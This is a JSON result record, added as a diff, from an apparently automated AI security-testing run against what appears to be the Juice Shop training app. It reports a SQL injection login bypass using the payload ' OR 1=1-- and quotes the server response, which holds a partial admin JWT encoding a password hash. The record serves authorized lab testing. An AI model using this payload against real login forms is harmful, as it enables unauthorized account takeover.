@@ -1,0 +1,22 @@
+{
+  "backend": "claude",
+  "closed_at": 1795463961.027539,
+  "cost_usd": 0.3143035,
+  "duration_ms": 31777,
+  "error": null,
+  "session_id": "834258a1-fe5d-426f-b3ae-636fbb5d2555",
+  "structured_output": {
+    "evidence_excerpt": "HTTP/1.1 200 OK\nAccess-Control-Allow-Origin: *\nX-Content-Type-Options: nosniff\nX-Frame-Options: SAMEORIGIN\nFeature-Policy: payment 'self'\nX-Recruiting: /#/jobs\nContent-Type: application/json; charset=utf-8\nContent-Length: 784\nETag: W/\"310-Blc7D0vgcy6FgFnKyhkpv2pAaFg\"\nVary: Accept-Encoding\nDate: Mon, 23 Nov 2026 19:59:06 GMT\nConnection: keep-alive\nKeep-Alive: timeout=5\n\n{\"authentication\":{\"token\":\"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIg",
+    "outcome": "done",
+    "summary": "POST /rest/user/login is vulnerable to SQLi auth bypass. Payload email=\"' OR 1=1--\" with any password returned HTTP 200 and a valid JWT for admin@juice-sh.op (role admin) with no valid credentials. Benign non-existent credential control returned 401 \"Invalid email or password.\" and single-quote-only email returned 500 Internal Server Error, confirming the bypass is distinguishable from normal behavior and from a raw parse error.",
+    "task_id": "t2"
+  },
+  "success": true,
+  "text": "{\"task_id\":\"t2\",\"outcome\":\"done\",\"summary\":\"POST /rest/user/login is vulnerable to SQLi auth bypass. Payload email=\\\"' OR 1=1--\\\" with any password returned HTTP 200 and a valid JWT for admin@juice-sh.op (role admin) with no valid credentials. Benign non-existent credential control returned 401 \\\"Invalid email or password.\\\" and single-quote-only email returned 500 Internal Server Error, confirming the bypass is distinguishable from normal behavior and from a raw parse error.\",\"evidence_excerpt\":\"HTTP/1.1 200 OK\\nAccess-Control-Allow-Origin: *\\nX-Content-Type-Options: nosniff\\nX-Frame-Options: SAMEORIGIN\\nFeature-Policy: payment 'self'\\nX-Recruiting: /#/jobs\\nContent-Type: application/json; charset=utf-8\\nContent-Length: 784\\nETag: W/\\\"310-Blc7D0vgcy6FgFnKyhkpv2pAaFg\\\"\\nVary: Accept-Encoding\\nDate: Mon, 23 Nov 2026 19:59:06 GMT\\nConnection: keep-alive\\nKeep-Alive: timeout=5\\n\\n{\\\"authentication\\\":{\\\"token\\\":\\\"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIg\"}",
+  "usage": {
+    "cached_input_tokens": 65597,
+    "input_tokens": 14441,
+    "output_tokens": 2218,
+    "reasoning_output_tokens": 0
+  }
+}
